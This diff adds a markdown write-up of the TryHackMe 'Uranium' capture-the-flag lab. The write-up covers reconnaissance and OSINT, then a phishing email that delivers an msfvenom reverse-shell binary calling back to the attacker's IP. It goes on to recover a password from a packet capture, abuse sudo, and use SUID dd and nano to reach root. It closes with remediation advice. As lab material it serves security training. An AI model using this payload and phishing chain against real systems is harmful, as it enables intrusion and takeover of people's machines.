@@ -1,1 +1,122 @@
+# TryHackMe: Uranium CTF — Write-up
+
+## Overview
+* **Room:** [Uranium CTF](https://tryhackme.com/room/uranium)
+* **Difficulty:** Hard
+* **Target IP:** `<MACHINE_IP>`
+* **Key Vectors:** OSINT, Email Phishing (Reverse Shell), PCAP Forensics, SUID Binary Abuse (`/bin/dd` & `nano`)
+
+---
+
+## 1. Reconnaissance & Enumeration
+
+### Port Scan
+Run an Nmap scan to identify open ports and services:
+
+```bash
+nmap -sC -sV -oN nmap_scan.txt <MACHINE_IP>
+```
+
+| Port | Service | Version / Details |
+| :--- | :--- | :--- |
+| **22/tcp** | SSH | OpenSSH 7.6p1 Ubuntu |
+| **25/tcp** | SMTP | Postfix smtpd |
+| **80/tcp** | HTTP | Apache httpd 2.4.29 (`Uranium Coin`) |
+
+### OSINT & Web Enumeration
+1. Inspect the website on port `80` (`http://<MACHINE_IP>`) to identify employee names and social media links.
+2. Locate the Twitter profile for employee `hakanbey` (`@hakanbe40520689`) to discover his internal email address: `hakanbey@uranium.thm`.
+
+---
+
+## 2. Initial Access (Phishing via SMTP)
+
+Since port `25` (SMTP) is open and `hakanbey` opens email attachments, send a reverse shell payload directly via `sendemail`.
+
+1. Generate a Linux reverse shell binary using `msfvenom`:
+   ```bash
+   msfvenom -p linux/x64/shell_reverse_tcp LHOST=<YOUR_TUN0_IP> LPORT=4444 -f elf -o application
+   chmod +x application
+   ```
+
+2. Start a Netcat listener on your local machine:
+   ```bash
+   nc -nlvp 4444
+   ```
+
+3. Send the phishing email with the malicious attachment to `hakanbey@uranium.thm`:
+   ```bash
+   sendemail -t hakanbey@uranium.thm -f attacker@uranium.thm -s <MACHINE_IP> -u "Important Update" -m "Please review the attached application." -a application -o tls=no
+   ```
+
+4. Catch the incoming reverse shell as user `hakanbey` and read the first flag:
+   ```bash
+   cat ~/user_1.txt
+   ```
+
+---
+
+## 3. Lateral Movement (`hakanbey` → `kral4`)
+
+### PCAP Forensics
+1. Check `/var/log/` and locate `hakanbey_network_log.pcap`.
+2. Transfer the `.pcap` file to your local machine and inspect the TCP stream in Wireshark (or filter with `strings`/`tshark`) to extract the password for `hakanbey` and the `./chat_with_kral4` binary.
+3. Stabilize your access by logging in via SSH using `hakanbey`'s recovered password:
+   ```bash
+   ssh hakanbey@<MACHINE_IP>
+   ```
+
+### Privilege Escalation to `kral4`
+1. Check `sudo` privileges for `hakanbey`:
+   ```bash
+   sudo -l
+   ```
+   *(Output shows `hakanbey` can run `/bin/bash` as `kral4`.)*
+
+2. Switch to user `kral4` and capture the second user flag:
+   ```bash
+   sudo -u kral4 /bin/bash -p
+   cat /home/kral4/user_2.txt
+   ```
+
+---
+
+## 4. Privilege Escalation (`kral4` → `web` → `root`)
+
+### Reading `web_flag.txt` via SUID `/bin/dd`
+1. Search for SUID binaries on the system:
+   ```bash
+   find / -perm -4000 2>/dev/null
+   ```
+2. Identify `/bin/dd` owned by the `web` user with the SUID bit set (`-rwsr-x--- 1 web kral4`).
+3. Use `/bin/dd` (per GTFOBins) to read `/var/www/html/web_flag.txt`:
+   ```bash
+   /bin/dd if=/var/www/html/web_flag.txt
+   ```
+
+### Escalating to `root` via SUID `nano`
+1. Check `kral4`'s local mail (`/var/mail/kral4`), which reveals a message from `root` stating that whenever `/var/www/html/index.html` is defaced/modified, `root` assigns SUID permissions to `/home/kral4/nano`.
+2. Copy `/bin/nano` into `/home/kral4/`:
+   ```bash
+   cp /bin/nano /home/kral4/nano
+   ```
+3. Use `/bin/dd` (running with `web` permissions) to overwrite or modify `/var/www/html/index.html`:
+   ```bash
+   echo "hacked" | /bin/dd of=/var/www/html/index.html
+   ```
+4. Wait ~1–2 minutes for the root cronjob to trigger, then verify SUID permissions on `/home/kral4/nano`:
+   ```bash
+   ls -la /home/kral4/nano
+   ```
+5. Use the SUID `nano` binary to read `/root/root.txt` directly (or modify `/etc/passwd` to grant `kral4` UID `0`):
+   ```bash
+   /home/kral4/nano /root/root.txt
+   ```
+
+---
+
+## 5. Remediation & Defense
+* **Email Filtering & Attachment Sandboxing:** Block executable ELF attachments at the SMTP gateway and restrict internal mail relay permissions.
+* **Least Privilege (`sudo` & SUID):** Remove unnecessary `sudo` rules allowing shell execution across user accounts and strip SUID bits from system utilities like `/bin/dd` and `nano`.
+* **Secure Log Storage:** Restrict read permissions on network packet captures in `/var/log/` and avoid transmitting credentials in plaintext.
 
